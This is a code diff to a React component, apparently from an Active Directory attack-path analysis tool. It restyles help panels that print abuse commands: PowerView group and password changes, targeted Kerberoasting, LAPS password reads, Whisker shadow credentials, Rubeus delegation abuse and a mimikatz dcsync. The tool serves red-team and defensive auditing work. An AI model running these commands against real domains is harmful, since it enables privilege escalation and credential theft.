@@ -14,8 +14,7 @@
 //
 // SPDX-License-Identifier: Apache-2.0
 
-import { Link } from '@mui/material';
-import { Typography } from 'doodle-ui';
+import { Link, Typography } from 'doodle-ui';
 import { FC } from 'react';
 import { AdcsEsc14ScenarioAWindows, AltSecIdentitiesBlurb } from '../AdcsEsc14ScenarioA';
 import CodeController from '../CodeController/CodeController';
@@ -59,7 +58,7 @@ const WindowsAbuse: FC<EdgeInfoProps & { targetId: string; haslaps: boolean }> =
                         (these examples comes from the PowerView help documentation):
                     </Typography>
 
-                    <Typography component={'pre'}>
+                    <Typography component='pre'>
                         {"$SecPassword = ConvertTo-SecureString 'Password123!' -AsPlainText -Force\n" +
                             "$Cred = New-Object System.Management.Automation.PSCredential('TESTLAB\\dfm.a', $SecPassword)"}
                     </Typography>
@@ -69,7 +68,7 @@ const WindowsAbuse: FC<EdgeInfoProps & { targetId: string; haslaps: boolean }> =
                         process as {sourceName}:
                     </Typography>
 
-                    <Typography component={'pre'}>
+                    <Typography component='pre'>
                         {"Add-DomainGroupMember -Identity 'Domain Admins' -Members 'harmj0y' -Credential $Cred"}
                     </Typography>
 
@@ -78,7 +77,7 @@ const WindowsAbuse: FC<EdgeInfoProps & { targetId: string; haslaps: boolean }> =
                         Get-DomainGroupMember:
                     </Typography>
 
-                    <Typography component={'pre'}>{"Get-DomainGroupMember -Identity 'Domain Admins'"}</Typography>
+                    <Typography component='pre'>{"Get-DomainGroupMember -Identity 'Domain Admins'"}</Typography>
                 </>
             );
         case 'User':
@@ -127,7 +126,7 @@ const WindowsAbuse: FC<EdgeInfoProps & { targetId: string; haslaps: boolean }> =
                         (these examples comes from the PowerView help documentation):
                     </Typography>
 
-                    <Typography component={'pre'}>
+                    <Typography component='pre'>
                         {"$SecPassword = ConvertTo-SecureString 'Password123!' -AsPlainText -Force\n" +
                             "$Cred = New-Object System.Management.Automation.PSCredential('TESTLAB\\dfm.a', $SecPassword)"}
                     </Typography>
@@ -136,7 +135,7 @@ const WindowsAbuse: FC<EdgeInfoProps & { targetId: string; haslaps: boolean }> =
                         Then create a secure string object for the password you want to set on the target user:
                     </Typography>
 
-                    <Typography component={'pre'}>
+                    <Typography component='pre'>
                         {"$UserPassword = ConvertTo-SecureString 'Password123!' -AsPlainText -Force"}
                     </Typography>
 
@@ -145,7 +144,7 @@ const WindowsAbuse: FC<EdgeInfoProps & { targetId: string; haslaps: boolean }> =
                         a process as {sourceName}:
                     </Typography>
 
-                    <Typography component={'pre'}>
+                    <Typography component='pre'>
                         {'Set-DomainUserPassword -Identity andy -AccountPassword $UserPassword -Credential $Cred'}
                     </Typography>
 
@@ -167,7 +166,7 @@ const WindowsAbuse: FC<EdgeInfoProps & { targetId: string; haslaps: boolean }> =
                             : `a member of ${sourceName} if you are not running a process as a member`}
                     </Typography>
 
-                    <Typography component={'pre'}>{'Whisker.exe add /target:<TargetPrincipal>'}</Typography>
+                    <Typography component='pre'>{'Whisker.exe add /target:<TargetPrincipal>'}</Typography>
 
                     <Typography variant='body2'>
                         For other optional parameters, view the Whisker documentation.
@@ -189,7 +188,7 @@ const WindowsAbuse: FC<EdgeInfoProps & { targetId: string; haslaps: boolean }> =
                         . To do this in conjunction with Set-DomainObject, first create a PSCredential object (these
                         examples comes from the PowerView help documentation):
                     </Typography>
-                    <Typography component={'pre'}>
+                    <Typography component='pre'>
                         {"$SecPassword = ConvertTo-SecureString 'Password123!' -AsPlainText -Force\n" +
                             "$Cred = New-Object System.Management.Automation.PSCredential('TESTLAB\\dfm.a', $SecPassword)"}
                     </Typography>
@@ -197,7 +196,7 @@ const WindowsAbuse: FC<EdgeInfoProps & { targetId: string; haslaps: boolean }> =
                         Then, use Set-DomainObject, optionally specifying $Cred if you are not already running a process
                         as {sourceName}:
                     </Typography>
-                    <Typography component={'pre'}>
+                    <Typography component='pre'>
                         {
                             "Set-DomainObject -Credential $Cred -Identity harmj0y -SET @{serviceprincipalname='nonexistent/BLAHBLAH'}"
                         }
@@ -205,12 +204,12 @@ const WindowsAbuse: FC<EdgeInfoProps & { targetId: string; haslaps: boolean }> =
                     <Typography variant='body2'>
                         After running this, you can use Get-DomainSPNTicket as follows:
                     </Typography>
-                    <Typography component={'pre'}>{'Get-DomainSPNTicket -Credential $Cred harmj0y | fl'}</Typography>
+                    <Typography component='pre'>Get-DomainSPNTicket -Credential $Cred harmj0y | fl</Typography>
                     <Typography variant='body2'>
                         The recovered hash can be cracked offline using the tool of your choice. Cleanup of the
                         ServicePrincipalName can be done with the Set-DomainObject command:
                     </Typography>
-                    <Typography component={'pre'}>
+                    <Typography component='pre'>
                         {'Set-DomainObject -Credential $Cred -Identity harmj0y -Clear serviceprincipalname'}
                     </Typography>
                 </>
@@ -268,7 +267,7 @@ const WindowsAbuse: FC<EdgeInfoProps & { targetId: string; haslaps: boolean }> =
                         <Typography variant='body2'>
                             Plaintext attributes can be read using a simple LDAP client. For example, with PowerView:
                         </Typography>
-                        <Typography component={'pre'}>
+                        <Typography component='pre'>
                             {
                                 'Get-DomainComputer "MachineName" -Properties "cn","ms-mcs-admpwd","ms-mcs-admpwdexpirationtime"'
                             }
@@ -276,13 +275,10 @@ const WindowsAbuse: FC<EdgeInfoProps & { targetId: string; haslaps: boolean }> =
                         <Typography variant='body2'>
                             Encrypted attributes can be decrypted using Microsoft's LAPS PowerShell module. For example:
                         </Typography>
-                        <Typography component={'pre'}>{'Get-LapsADPassword "WIN10" -AsPlainText'}</Typography>
+                        <Typography component='pre'>Get-LapsADPassword "WIN10" -AsPlainText</Typography>
                         <Typography variant='body2'>
                             The encrypted attributes can also be retrieved and decrypted using{' '}
-                            <Link
-                                target='_blank'
-                                rel='noopener noreferrer'
-                                href='https://github.com/xpn/RandomTSScripts/tree/master/lapsv2decrypt'>
+                            <Link href='https://github.com/xpn/RandomTSScripts/tree/master/lapsv2decrypt'>
                                 lapsv2decrypt
                             </Link>{' '}
                             (dotnet or BOF).
@@ -299,7 +295,7 @@ const WindowsAbuse: FC<EdgeInfoProps & { targetId: string; haslaps: boolean }> =
                                 : `a member of ${sourceName} if you are not running a process as a member`}
                         </Typography>
 
-                        <Typography component={'pre'}>{'Whisker.exe add /target:<TargetPrincipal>'}</Typography>
+                        <Typography component='pre'>{'Whisker.exe add /target:<TargetPrincipal>'}</Typography>
 
                         <Typography variant='body2'>
                             For other optional parameters, view the Whisker documentation.
@@ -316,7 +312,7 @@ const WindowsAbuse: FC<EdgeInfoProps & { targetId: string; haslaps: boolean }> =
                             Powermad project can be used to add a new attacker-controlled computer account:
                         </Typography>
 
-                        <Typography component={'pre'}>
+                        <Typography component='pre'>
                             {
                                 "New-MachineAccount -MachineAccount attackersystem -Password $(ConvertTo-SecureString 'Summer2018!' -AsPlainText -Force)"
                             }
@@ -327,7 +323,7 @@ const WindowsAbuse: FC<EdgeInfoProps & { targetId: string; haslaps: boolean }> =
                             computer account:
                         </Typography>
 
-                        <Typography component={'pre'}>
+                        <Typography component='pre'>
                             $ComputerSid = Get-DomainComputer attackersystem -Properties objectsid | Select -Expand
                             objectsid
                         </Typography>
@@ -337,7 +333,7 @@ const WindowsAbuse: FC<EdgeInfoProps & { targetId: string; haslaps: boolean }> =
                             and get the binary bytes for the new DACL/ACE:
                         </Typography>
 
-                        <Typography component={'pre'}>
+                        <Typography component='pre'>
                             {'$SD = New-Object Security.AccessControl.RawSecurityDescriptor -ArgumentList "O:BAD:(A;;CCDCLCSWRPWPDTLOCRSDRCWDWO;;;$($ComputerSid))"\n' +
                                 '$SDBytes = New-Object byte[] ($SD.BinaryLength)\n' +
                                 '$SD.GetBinaryForm($SDBytes, 0)'}
@@ -349,7 +345,7 @@ const WindowsAbuse: FC<EdgeInfoProps & { targetId: string; haslaps: boolean }> =
                             again using PowerView in this case:
                         </Typography>
 
-                        <Typography component={'pre'}>
+                        <Typography component='pre'>
                             {
                                 "Get-DomainComputer $TargetComputer | Set-DomainObject -Set @{'msds-allowedtoactonbehalfofotheridentity'=$SDBytes}"
                             }
@@ -359,7 +355,7 @@ const WindowsAbuse: FC<EdgeInfoProps & { targetId: string; haslaps: boolean }> =
                             We can then use Rubeus to hash the plaintext password into its RC4_HMAC form:
                         </Typography>
 
-                        <Typography component={'pre'}>{'Rubeus.exe hash /password:Summer2018!'}</Typography>
+                        <Typography component='pre'>Rubeus.exe hash /password:Summer2018!</Typography>
 
                         <Typography variant='body2'>
                             And finally we can use Rubeus' *s4u* module to get a service ticket for the service name
@@ -367,7 +363,7 @@ const WindowsAbuse: FC<EdgeInfoProps & { targetId: string; haslaps: boolean }> =
                             and in this case grants us access to the file system of the TARGETCOMPUTER:
                         </Typography>
 
-                        <Typography component={'pre'}>
+                        <Typography component='pre'>
                             {
                                 'Rubeus.exe s4u /user:attackersystem$ /rc4:EF266C6B963C0BB683941032008AD47F /impersonateuser:admin /msdsspn:cifs/TARGETCOMPUTER.testlab.local /ptt'
                             }
@@ -404,7 +400,7 @@ const WindowsAbuse: FC<EdgeInfoProps & { targetId: string; haslaps: boolean }> =
                                 : `a member of ${sourceName} if you are not running a process as a member`}
                         </Typography>
 
-                        <Typography component={'pre'}>{'Whisker.exe add /target:<TargetPrincipal>'}</Typography>
+                        <Typography component='pre'>{'Whisker.exe add /target:<TargetPrincipal>'}</Typography>
 
                         <Typography variant='body2'>
                             For other optional parameters, view the Whisker documentation.
@@ -421,7 +417,7 @@ const WindowsAbuse: FC<EdgeInfoProps & { targetId: string; haslaps: boolean }> =
                             Powermad project can be used to add a new attacker-controlled computer account:
                         </Typography>
 
-                        <Typography component={'pre'}>
+                        <Typography component='pre'>
                             {
                                 "New-MachineAccount -MachineAccount attackersystem -Password $(ConvertTo-SecureString 'Summer2018!' -AsPlainText -Force)"
                             }
@@ -432,7 +428,7 @@ const WindowsAbuse: FC<EdgeInfoProps & { targetId: string; haslaps: boolean }> =
                             computer account:
                         </Typography>
 
-                        <Typography component={'pre'}>
+                        <Typography component='pre'>
                             $ComputerSid = Get-DomainComputer attackersystem -Properties objectsid | Select -Expand
                             objectsid
                         </Typography>
@@ -442,7 +438,7 @@ const WindowsAbuse: FC<EdgeInfoProps & { targetId: string; haslaps: boolean }> =
                             and get the binary bytes for the new DACL/ACE:
                         </Typography>
 
-                        <Typography component={'pre'}>
+                        <Typography component='pre'>
                             {'$SD = New-Object Security.AccessControl.RawSecurityDescriptor -ArgumentList "O:BAD:(A;;CCDCLCSWRPWPDTLOCRSDRCWDWO;;;$($ComputerSid))"\n' +
                                 '$SDBytes = New-Object byte[] ($SD.BinaryLength)\n' +
                                 '$SD.GetBinaryForm($SDBytes, 0)'}
@@ -454,7 +450,7 @@ const WindowsAbuse: FC<EdgeInfoProps & { targetId: string; haslaps: boolean }> =
                             again using PowerView in this case:
                         </Typography>
 
-                        <Typography component={'pre'}>
+                        <Typography component='pre'>
                             {
                                 "Get-DomainComputer $TargetComputer | Set-DomainObject -Set @{'msds-allowedtoactonbehalfofotheridentity'=$SDBytes}"
                             }
@@ -464,7 +460,7 @@ const WindowsAbuse: FC<EdgeInfoProps & { targetId: string; haslaps: boolean }> =
                             We can then use Rubeus to hash the plaintext password into its RC4_HMAC form:
                         </Typography>
 
-                        <Typography component={'pre'}>{'Rubeus.exe hash /password:Summer2018!'}</Typography>
+                        <Typography component='pre'>Rubeus.exe hash /password:Summer2018!</Typography>
 
                         <Typography variant='body2'>
                             And finally we can use Rubeus' *s4u* module to get a service ticket for the service name
@@ -472,7 +468,7 @@ const WindowsAbuse: FC<EdgeInfoProps & { targetId: string; haslaps: boolean }> =
                             and in this case grants us access to the file system of the TARGETCOMPUTER:
                         </Typography>
 
-                        <Typography component={'pre'}>
+                        <Typography component='pre'>
                             {
                                 'Rubeus.exe s4u /user:attackersystem$ /rc4:EF266C6B963C0BB683941032008AD47F /impersonateuser:admin /msdsspn:cifs/TARGETCOMPUTER.testlab.local /ptt'
                             }
@@ -492,7 +488,7 @@ const WindowsAbuse: FC<EdgeInfoProps & { targetId: string; haslaps: boolean }> =
                         dcsync attack using mimikatz. To grab the credential of the user harmj0y using these rights:
                     </Typography>
 
-                    <Typography component={'pre'}>{'lsadump::dcsync /domain:testlab.local /user:harmj0y'}</Typography>
+                    <Typography component='pre'>lsadump::dcsync /domain:testlab.local /user:harmj0y</Typography>
 
                     <Typography variant='body1'>Generic Descendent Object Takeover</Typography>
                     <Typography variant='body2'>
@@ -507,7 +503,7 @@ const WindowsAbuse: FC<EdgeInfoProps & { targetId: string; haslaps: boolean }> =
                         '00000000-0000-0000-0000-000000000000':
                     </Typography>
 
-                    <Typography component={'pre'}>
+                    <Typography component='pre'>
                         {'$Guids = Get-DomainGUIDMap\n' +
                             "$AllObjectsPropertyGuid = $Guids.GetEnumerator() | ?{$_.value -eq 'All'} | select -ExpandProperty name"}
                     </Typography>
@@ -517,7 +513,7 @@ const WindowsAbuse: FC<EdgeInfoProps & { targetId: string; haslaps: boolean }> =
                         control of all descendant objects:
                     </Typography>
 
-                    <Typography component={'pre'}>
+                    <Typography component='pre'>
                         {
                             "$ACE = New-ADObjectAccessControlEntry -Verbose -PrincipalIdentity 'JKOHLER' -Right GenericAll -AccessControlType Allow -InheritanceType All -InheritedObjectType $AllObjectsPropertyGuid"
                         }
@@ -525,7 +521,7 @@ const WindowsAbuse: FC<EdgeInfoProps & { targetId: string; haslaps: boolean }> =
 
                     <Typography variant='body2'>Finally, we will apply this ACE to the domain:</Typography>
 
-                    <Typography component={'pre'}>
+                    <Typography component='pre'>
                         {'$DomainDN = "DC=dumpster,DC=fire"\n' +
                             '$dsEntry = [ADSI]"LDAP://$DomainDN"\n' +
                             "$dsEntry.PsBase.Options.SecurityMasks = 'Dacl'\n" +
@@ -548,7 +544,7 @@ const WindowsAbuse: FC<EdgeInfoProps & { targetId: string; haslaps: boolean }> =
                         from all computer objects in the "Workstations" OU:
                     </Typography>
 
-                    <Typography component={'pre'}>
+                    <Typography component='pre'>
                         {'$Guids = Get-DomainGUIDMap\n' +
                             "$AdmPropertyGuid = $Guids.GetEnumerator() | ?{$_.value -eq 'ms-Mcs-AdmPwd'} | select -ExpandProperty name\n" +
                             "$CompPropertyGuid = $Guids.GetEnumerator() | ?{$_.value -eq 'Computer'} | select -ExpandProperty name\n" +
@@ -588,13 +584,7 @@ const WindowsAbuse: FC<EdgeInfoProps & { targetId: string; haslaps: boolean }> =
                         From a compromised domain-joined Windows machine, you can exploit this gPLink manipulation path
                         with Powermad, PowerView, and native Windows functionality. For requirements and implementation
                         details, see{' '}
-                        <Link
-                            target='_blank'
-                            rel='noopener noreferrer'
-                            href='https://labs.withsecure.com/publications/ou-having-a-laugh'>
-                            this article
-                        </Link>
-                        .
+                        <Link href='https://labs.withsecure.com/publications/ou-having-a-laugh'>this article</Link>.
                     </Typography>
 
                     <Typography variant='body2'>
@@ -624,10 +614,7 @@ const WindowsAbuse: FC<EdgeInfoProps & { targetId: string; haslaps: boolean }> =
                     <Typography variant='body2'>
                         On a domain-joined Windows machine, you can edit GPOs with the native Group Policy Management
                         Console (GPMC). On a non-domain-joined Windows machine, use the{' '}
-                        <Link target='_blank' rel='noopener noreferrer' href='https://github.com/CCob/DRSAT'>
-                            DRSAT (Disconnected RSAT)
-                        </Link>{' '}
-                        tool.
+                        <Link href='https://github.com/CCob/DRSAT'>DRSAT (Disconnected RSAT)</Link> tool.
                     </Typography>
                 </>
             );
@@ -660,7 +647,7 @@ const WindowsAbuse: FC<EdgeInfoProps & { targetId: string; haslaps: boolean }> =
                         '00000000-0000-0000-0000-000000000000':
                     </Typography>
 
-                    <Typography component={'pre'}>
+                    <Typography component='pre'>
                         {'$Guids = Get-DomainGUIDMap\n' +
                             "$AllObjectsPropertyGuid = $Guids.GetEnumerator() | ?{$_.value -eq 'All'} | select -ExpandProperty name"}
                     </Typography>
@@ -670,7 +657,7 @@ const WindowsAbuse: FC<EdgeInfoProps & { targetId: string; haslaps: boolean }> =
                         control of all descendant objects:
                     </Typography>
 
-                    <Typography component={'pre'}>
+                    <Typography component='pre'>
                         {
                             "$ACE = New-ADObjectAccessControlEntry -Verbose -PrincipalIdentity 'JKOHLER' -Right GenericAll -AccessControlType Allow -InheritanceType All -InheritedObjectType $AllObjectsPropertyGuid"
                         }
@@ -678,7 +665,7 @@ const WindowsAbuse: FC<EdgeInfoProps & { targetId: string; haslaps: boolean }> =
 
                     <Typography variant='body2'>Finally, we will apply this ACE to our target OU:</Typography>
 
-                    <Typography component={'pre'}>
+                    <Typography component='pre'>
                         {'$OU = Get-DomainOU -Raw (OU GUID)\n' +
                             '$DsEntry = $OU.GetDirectoryEntry()\n' +
                             "$dsEntry.PsBase.Options.SecurityMasks = 'Dacl'\n" +
@@ -701,7 +688,7 @@ const WindowsAbuse: FC<EdgeInfoProps & { targetId: string; haslaps: boolean }> =
                         from all computer objects in the "Workstations" OU:
                     </Typography>
 
-                    <Typography component={'pre'}>
+                    <Typography component='pre'>
                         {'$Guids = Get-DomainGUIDMap\n' +
                             "$AdmPropertyGuid = $Guids.GetEnumerator() | ?{$_.value -eq 'ms-Mcs-AdmPwd'} | select -ExpandProperty name\n" +
                             "$CompPropertyGuid = $Guids.GetEnumerator() | ?{$_.value -eq 'Computer'} | select -ExpandProperty name\n" +
@@ -741,13 +728,7 @@ const WindowsAbuse: FC<EdgeInfoProps & { targetId: string; haslaps: boolean }> =
                         From a compromised domain-joined Windows machine, you can exploit this gPLink manipulation path
                         with Powermad, PowerView, and native Windows functionality. For requirements and implementation
                         details, see{' '}
-                        <Link
-                            target='_blank'
-                            rel='noopener noreferrer'
-                            href='https://labs.withsecure.com/publications/ou-having-a-laugh'>
-                            this article
-                        </Link>
-                        .
+                        <Link href='https://labs.withsecure.com/publications/ou-having-a-laugh'>this article</Link>.
                     </Typography>
 
                     <Typography variant='body2'>
@@ -871,10 +852,7 @@ const WindowsAbuse: FC<EdgeInfoProps & { targetId: string; haslaps: boolean }> =
                         From a compromised domain-joined Windows machine, you can exploit this gPLink manipulation path
                         with Powermad, PowerView, and native Windows functionality. For site-specific requirements and
                         implementation details, see{' '}
-                        <Link
-                            target='_blank'
-                            rel='noopener noreferrer'
-                            href='https://www.synacktiv.com/publications/site-unseen-enumerating-and-attacking-active-directory-sites'>
+                        <Link href='https://www.synacktiv.com/publications/site-unseen-enumerating-and-attacking-active-directory-sites'>
                             the Site Unseen article
                         </Link>
                         .
